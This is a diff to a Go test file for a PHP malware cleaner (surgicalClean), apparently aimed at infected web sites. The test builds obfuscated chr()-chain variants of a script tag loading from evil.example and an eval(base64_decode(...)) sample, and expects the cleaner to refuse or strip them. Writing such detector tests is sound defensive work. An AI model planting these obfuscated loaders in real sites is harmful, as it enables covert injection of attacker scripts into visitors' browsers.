@@ -3,6 +3,7 @@ package checks
 import (
 	"os"
 	"path/filepath"
+	"strconv"
 	"strings"
 	"testing"
 
@@ -321,5 +322,49 @@ func TestSurgicalCleanKeepsHarmlessDecodedValues(t *testing.T) {
 	content := "<?php\n$host = 'db.example';\neval(base64_decode('" + strings.Repeat("QUJDREVGRw==", 20) + "'));\n?>\n<?php echo esc_html($_GET['s']);\n"
 	if got, _, err := surgicalClean([]byte(content)); err != nil || got != "<?php\n$host = 'db.example';\n?>\n<?php echo esc_html($_GET['s']);\n" {
 		t.Fatalf("error %v, cleaned content:\n%s", err, got)
+	}
+}
+
+// A character table may search and count. Once its value can reach the page or
+// other code, only an operator can tell what it spells.
+func TestSurgicalCleanRefusesChainThatLeavesItsTable(t *testing.T) {
+	var filled []string
+	for _, c := range []byte("<script src=//evil.example/a.js></script>") {
+		filled = append(filled, "chr("+strconv.Itoa(int(c))+")", "chr(1)")
+	}
+	const low = "chr(1).chr(2).chr(3).chr(4).chr(5)"
+	for name, code := range map[string]string{
+		"filler":          "echo str_replace(\"\\x01\", '', " + strings.Join(filled, ".") + ");",
+		"filler in table": "$t = " + strings.Join(filled, ".") + ";\necho strtr($t, array(\"\\x01\" => ''));",
+		"xor":             "$k = " + low + ";\n$d = 'x' ^ $k;\necho $d;",
+		"inverted":        "echo ~(" + low + ");",
+		"replacement":     "$k = " + low + ";\necho strtr('abcde', 'abcde', $k) ^ 'abcde';",
+		"stored":          "update_option('zq', " + low + ");",
+		"returned":        "function zq() { return " + low + "; }",
+		"element":         "$t['a'] = " + low + ";\nforeach ($t as $v) { echo $v ^ 'abcde'; }",
+		"constant":        "define('ZQ', " + low + ");",
+		"second chain":    "$a = " + low + ";\n$b = " + low + ";\necho strtr('x', $a, 'y'), $b;",
+	} {
+		t.Run(name, func(t *testing.T) {
+			got, _, err := surgicalClean([]byte("<?php\n" + code + "\necho 'site';\n" + remoteLoaderLine + "\n"))
+			if err == nil || !strings.Contains(err.Error(), "manual review required") {
+				t.Fatalf("error %v, cleaned content:\n%s", err, got)
+			}
+		})
+	}
+	for name, code := range map[string]string{
+		"search":   "$t = " + low + ";\necho str_replace(array($t), '', $s);",
+		"trim":     "echo trim($s, " + low + ");",
+		"lookup":   "$t = " + low + ";\nif (strpos($t, $c) !== false) { echo 'x'; }",
+		"letters":  "$t = chr(65).chr(66).chr(67).chr(68).chr(69).chr(70);\necho strtr($s, $t, 'abcdef');",
+		"property": "class A { private $t; function a() { $this->t = " + low + "; } function b($s) { return strtr($s, $this->t, 'abcde'); } }",
+		"quoted":   "$doc = '" + low + "';\necho $doc;",
+	} {
+		t.Run(name, func(t *testing.T) {
+			site := "<?php\n" + code + "\necho 'site';\n"
+			if got, _, err := surgicalClean([]byte(site + remoteLoaderLine + "\n")); err != nil || got != site {
+				t.Fatalf("error %v, cleaned content:\n%s", err, got)
+			}
+		})
 	}
 }
